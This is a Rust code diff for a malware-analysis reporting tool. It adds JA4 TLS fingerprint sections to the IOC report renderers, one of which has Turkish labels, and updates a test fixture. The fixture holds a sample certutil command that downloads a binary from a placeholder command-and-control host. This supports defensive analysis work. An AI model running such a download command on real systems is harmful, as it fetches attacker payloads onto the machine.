@@ -129,6 +129,7 @@ pub fn render_defanged_iocs(report: &AnalysisReport) -> String {
     );
     push_section(&mut out, "HTTP Requests", &report.iocs.http_requests, false);
     push_section(&mut out, "TLS JA3 Hashes", &report.iocs.ja3_hashes, false);
+    push_section(&mut out, "TLS JA4 Hashes", &report.iocs.ja4_hashes, false);
     push_section(
         &mut out,
         "Mutexes & Named Pipes",
@@ -352,6 +353,7 @@ pub fn render_markdown_summary(report: &AnalysisReport) -> String {
         ("Ağ Bağlantıları", &report.iocs.network_endpoints, true),
         ("HTTP İstekleri", &report.iocs.http_requests, false),
         ("TLS JA3 Parmak İzleri", &report.iocs.ja3_hashes, false),
+        ("TLS JA4 Parmak İzleri", &report.iocs.ja4_hashes, false),
         ("Mutex & Named Pipes", &report.iocs.mutexes_and_pipes, false),
         ("Bırakılan Dosyalar", &report.iocs.dropped_files, false),
         ("Registry Anahtarları", &report.iocs.registry_keys, false),
@@ -1410,6 +1412,7 @@ mod tests {
                 commands: vec!["certutil -urlcache -f http://c2.example.invalid/a.bin".to_string()],
                 http_requests: Vec::new(),
                 ja3_hashes: Vec::new(),
+                ja4_hashes: Vec::new(),
                 mutexes_and_pipes: Vec::new(),
             },
             total_events: 5,
